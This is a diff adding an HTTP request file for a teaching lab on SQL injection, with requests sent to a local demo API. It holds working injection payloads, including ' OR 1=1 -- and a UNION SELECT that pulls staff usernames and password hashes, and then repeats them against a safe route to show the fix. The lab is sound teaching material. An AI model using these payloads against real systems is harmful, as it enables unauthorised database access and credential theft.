@@ -1,0 +1,27 @@
+### Lab 11 – SQL injection demo. Send the requests in order and watch the server terminal.
+### The q values are URL-encoded (%25 = %, %27 = ', %20 = space, %2D = -).
+
+@base = http://localhost:3000/api
+
+### 1. Normal search: "mouse"
+GET {{base}}/search-unsafe?q=mouse
+
+### 2. A single quote breaks the SQL → 500 (look at the terminal)
+GET {{base}}/search-unsafe?q=%27
+
+### 3. Injection: q =  %' OR 1=1 --
+###    The archived (secret) product appears.
+GET {{base}}/search-unsafe?q=%25%27%20OR%201%3D1%20%2D%2D
+
+### 4. Injection: q =  %' UNION SELECT id, username, password_hash, 0 FROM staff --
+###    Data from a completely different table appears.
+GET {{base}}/search-unsafe?q=%25%27%20UNION%20SELECT%20id%2C%20username%2C%20password_hash%2C%200%20FROM%20staff%20%2D%2D
+
+### 5–7. The same three inputs against the SAFE route (after step 4 of the sheet)
+GET {{base}}/search?q=mouse
+
+###
+GET {{base}}/search?q=%25%27%20OR%201%3D1%20%2D%2D
+
+###
+GET {{base}}/search?q=%25%27%20UNION%20SELECT%20id%2C%20username%2C%20password_hash%2C%200%20FROM%20staff%20%2D%2D
